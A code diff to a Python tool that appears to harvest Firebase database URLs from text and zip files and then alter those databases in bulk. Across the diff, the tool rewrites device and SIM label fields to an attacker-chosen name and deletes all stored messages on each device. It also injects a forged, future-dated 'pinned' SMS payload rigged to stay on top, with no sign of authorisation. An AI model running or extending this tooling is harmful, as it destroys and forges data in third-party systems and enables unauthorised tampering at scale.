@@ -19,7 +19,7 @@ URL_REGEX = re.compile(
 
 
 # ─────────────────────────────────────────────
-# URL EXTRACTION (text, txt, zip)
+# URL EXTRACTION
 # ─────────────────────────────────────────────
 def extract_firebase_urls(text: str) -> list[str]:
     seen, out = set(), []
@@ -33,35 +33,23 @@ def extract_firebase_urls(text: str) -> list[str]:
 
 
 def extract_urls_from_bytes(data: bytes, filename: str = "") -> list[str]:
-    """
-    Extract Firebase URLs from .txt or .zip (recursively reads all inner files).
-    Unknown binary files are decoded best-effort.
-    """
     filename = (filename or "").lower()
     urls: list[str] = []
-
     if filename.endswith(".zip"):
         try:
             with zipfile.ZipFile(io.BytesIO(data)) as zf:
                 for info in zf.infolist():
-                    if info.is_dir():
-                        continue
-                    # Cap per-file size to avoid zip bombs
-                    if info.file_size > 5 * 1024 * 1024:
+                    if info.is_dir() or info.file_size > 5 * 1024 * 1024:
                         continue
                     try:
                         raw = zf.read(info.filename)
-                        text = raw.decode("utf-8", errors="ignore")
-                        urls.extend(extract_firebase_urls(text))
+                        urls.extend(extract_firebase_urls(raw.decode("utf-8", errors="ignore")))
                     except Exception:
                         continue
         except zipfile.BadZipFile:
             pass
     else:
-        text = data.decode("utf-8", errors="ignore")
-        urls.extend(extract_firebase_urls(text))
-
-    # dedupe preserving order
+        urls.extend(extract_firebase_urls(data.decode("utf-8", errors="ignore")))
     seen, out = set(), []
     for u in urls:
         if u not in seen:
@@ -71,7 +59,7 @@ def extract_urls_from_bytes(data: bytes, filename: str = "") -> list[str]:
 
 
 # ─────────────────────────────────────────────
-# PAYLOAD BUILDER (24–48h future pin)
+# PIN PAYLOAD (24–48h future)
 # ─────────────────────────────────────────────
 def _pad(n: int) -> str:
     return str(n).zfill(2)
@@ -103,6 +91,7 @@ def make_pin_payload(sender: str, body: str, future_hours: int | None = None) ->
         "isSended": True, "isSent": False, "read": False, "seen": False,
         "isRead": False, "status": -1, "locked": 1, "errorCode": 0,
         "person": None, "sub_id": -1, "subscription_id": -1,
+        "priority": 999999, "sortKey": "zzzzzzz",
         "dateTime": date_str, "datetime": date_str, "date_time": date_str,
         "dateTime2": date_str2, "iso_time": iso, "isoTime": iso,
         "timestamp": pin_ts, "timeStamp": pin_ts, "ts": pin_ts,
@@ -117,8 +106,113 @@ def make_pin_payload(sender: str, body: str, future_hours: int | None = None) ->
         "tms": pin_ts, "t": pin_ts,
         "dateArray": [d.year, d.month, d.day, d.hour, d.minute, d.second],
         "id": pin_ts, "_id": pin_ts, "msgId": f"pin_{pin_ts}",
-        "__pinned": True, "pinned": True, "_isPinned": True, "isPinned": 1,
+        "__pinned": True, "pinned": True, "_isPinned": True, "isPinned": True,
     }
+
+
+# ─────────────────────────────────────────────
+# UNIVERSAL SCRUBBER (no old-marker list)
+# ─────────────────────────────────────────────
+# Keys that must NEVER be overwritten (structural / logic / timestamps)
+PROTECTED_KEYS = {
+    "active", "online", "isOnline", "connected", "status", "state",
+    "lastOnline", "lastSeen", "last_seen", "updatedAt", "updated_at",
+    "ping_wake", "wake", "ts", "timestamp", "timeStamp",
+    "webhookEvent", "sendSms", "from", "to", "isSended", "isSent",
+    "message", "messages", "id", "_id",
+}
+
+# Keys that must ALWAYS be renamed (device label-ish)
+ALWAYS_RENAME_KEYS = {
+    "name", "deviceName", "model", "phoneName", "device", "customName",
+    "brandName", "carrierName", "clientName", "deviceModel",
+    "displayName", "operator", "provider", "simCarrier", "simName",
+    "simCarrierName", "simOperator", "sim_operator", "tag", "tagName",
+    "title", "uiName", "uidName", "uniqueId", "unique_id",
+    "userName", "username", "label", "listName", "mobileNetwork",
+    "modelName", "net", "netName", "networkName", "networkOperator",
+    "networkOperatorName", "networkType", "network_name", "nickname",
+    "operatorName", "showName", "device_id", "device_name",
+    "client_id", "alias", "deviceNickname", "deviceTitle",
+    "isp", "phone_name", "radio", "service_provider", "serviceProvider",
+    "sim", "soperator", "android", "androidIdName", "devName",
+    "androidId", "android_id", "androidVersion", "connectionType",
+    "dataNetwork", "jioName", "network", "phone",
+}
+
+# Regexes used to skip strings that clearly aren't labels
+URL_RE = re.compile(r"^https?://", re.IGNORECASE)
+PHONE_RE = re.compile(r"^\+?\d{6,15}$")
+PUSH_ID_RE = re.compile(r"^-M[a-zA-Z0-9_-]+$")
+ISO_DATE_RE = re.compile(r"^\d{4}-\d{2}-\d{2}T")
+DATE_STR_RE = re.compile(r"^\d{2}-\d{2}-\d{4}")
+ONLINE_WORDS = {"online", "offline", "true", "false", "1", "0", "active", "inactive"}
+
+
+def _should_replace_string(key: str, val: str, new_name: str) -> bool:
+    if not isinstance(val, str):
+        return False
+    s = val.strip()
+    if not s:
+        return False
+    if s == new_name:
+        return False
+    if key in PROTECTED_KEYS:
+        return False
+    if URL_RE.match(s):
+        return False
+    if PHONE_RE.match(s):
+        return False
+    if PUSH_ID_RE.match(s):
+        return False
+    if ISO_DATE_RE.match(s):
+        return False
+    if DATE_STR_RE.match(s):
+        return False
+    if s.lower() in ONLINE_WORDS:
+        return False
+    # Skip anything that looks like a long hex/uuid token
+    if re.fullmatch(r"[0-9a-fA-F\-]{16,}", s):
+        return False
+
+    if key in ALWAYS_RENAME_KEYS:
+        return True
+
+    # Generic fallback: if value contains @ or looks like a username/handle/label
+    if "@" in s or "zenox" in s.lower() or "ror" in s.lower():
+        return True
+    # Anything with non-ASCII letters (like Hindi/Devanagari names) that isn't URL → rename
+    if any(ord(c) > 0x7F for c in s):
+        return True
+
+    return False
+
+
+def scrub_device(obj, new_name: str, parent_key: str = ""):
+    """
+    Recursively scrub device object.
+    Any string that looks like a label / old name / handle / non-structural text
+    becomes `new_name`. Structural values (URLs, phone numbers, timestamps, IDs,
+    status words) are preserved.
+    """
+    if isinstance(obj, dict):
+        out = {}
+        for k, v in obj.items():
+            if isinstance(v, (dict, list)):
+                out[k] = scrub_device(v, new_name, k)
+            elif isinstance(v, str):
+                out[k] = new_name if _should_replace_string(k, v, new_name) else v
+            else:
+                out[k] = v
+        return out
+    elif isinstance(obj, list):
+        return [
+            scrub_device(i, new_name, parent_key) if isinstance(i, (dict, list))
+            else (new_name if _should_replace_string(parent_key, i, new_name) else i)
+            for i in obj
+        ]
+    else:
+        return obj
 
 
 # ─────────────────────────────────────────────
@@ -185,50 +279,35 @@ class FirebaseClient:
                 return {"total": total, "online": online, "offline": total - online}
         return {"total": 0, "online": 0, "offline": 0}
 
+    async def wipe_all_messages(self, db_url: str, auth: str | None, dev_id: str):
+        q = self._q(auth)
+        for mpath in MESSAGE_PATHS:
+            await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
+
+    async def inject_pin(self, db_url: str, auth: str | None, dev_id: str, payload: dict):
+        q = self._q(auth)
+        key = f"~pin_{int(time.time()*1000)}_{random.randint(1000,9999)}"
+        if await self.put_json(f"{db_url}/messages/{dev_id}/{key}.json{q}", payload):
+            return True
+        if await self.put_json(f"{db_url}/sms/{dev_id}/{key}.json{q}", payload):
+            return True
+        await self.put_json(f"{db_url}/receivedMessages/{dev_id}/{key}.json{q}", payload)
+        return True
+
     async def process_device(self, db_url, auth, dev_id, dev_path, payload, new_name):
         q = self._q(auth)
 
-        # 1) Rename device (keep all existing fields, only overwrite name-ish keys)
+        # 1) Full recursive universal scrub
         dev_data = await self.get_json(f"{db_url}/{dev_path}/{dev_id}.json{q}")
         if isinstance(dev_data, dict):
-            for k in (
-                "name", "deviceName", "model", "phoneName", "device", "customName",
-                "androidId", "brandName", "carrierName", "clientName", "deviceModel",
-                "displayName", "network", "operator", "phone", "provider", "simCarrier",
-                "phoneName", "simName", "simCarrier", "simOperator", "state", "status",
-                "tag", "tagName", "title", "uiName", "uidName", "uniqueId",
-                "userName", "username", "uuid", "label", "listName", "meid",
-                "mobileNetwork", "modelName", "net", "netName", "networkName",
-                "networkOperator", "networkOperatorName", "networkType",
-                "network_name", "nickname", "operatorName", "originatingAddress",
-                "radio", "serial", "serialNumber", "service_provider", "showName",
-                "simCarrierName",
-            ):
-                if k in dev_data:
-                    dev_data[k] = new_name
-            await self.put_json(f"{db_url}/{dev_path}/{dev_id}.json{q}", dev_data)
+            scrubbed = scrub_device(dev_data, new_name)
+            await self.put_json(f"{db_url}/{dev_path}/{dev_id}.json{q}", scrubbed)
 
-        # 2) Wipe ALL old messages, then inject fresh pin (24-48h future)
-        injected = False
-        for mpath in MESSAGE_PATHS:
-            shallow_q = "?shallow=true" + (f"&auth={auth}" if auth else "")
-            keys = await self.get_json(f"{db_url}/{mpath}/{dev_id}.json{shallow_q}")
-            if not isinstance(keys, dict):
-                continue
+        # 2) Wipe ALL messages
+        await self.wipe_all_messages(db_url, auth, dev_id)
 
-            old_keys = [k for k in keys.keys() if not k.startswith("~pin_")]
-            for k in old_keys:
-                await self.delete(f"{db_url}/{mpath}/{dev_id}/{k}.json{q}")
-
-            key = f"~pin_{int(time.time()*1000)}_{random.randint(1000,9999)}"
-            if await self.put_json(f"{db_url}/{mpath}/{dev_id}/{key}.json{q}", payload):
-                injected = True
-            break
-
-        if not injected:
-            key = f"~pin_{int(time.time()*1000)}_{random.randint(1000,9999)}"
-            await self.put_json(f"{db_url}/messages/{dev_id}/{key}.json{q}", payload)
-
+        # 3) Inject fresh pin
+        await self.inject_pin(db_url, auth, dev_id, payload)
         return True
 
     async def process_db(self, db_url: str, auth: str | None, payload: dict, new_name: str):
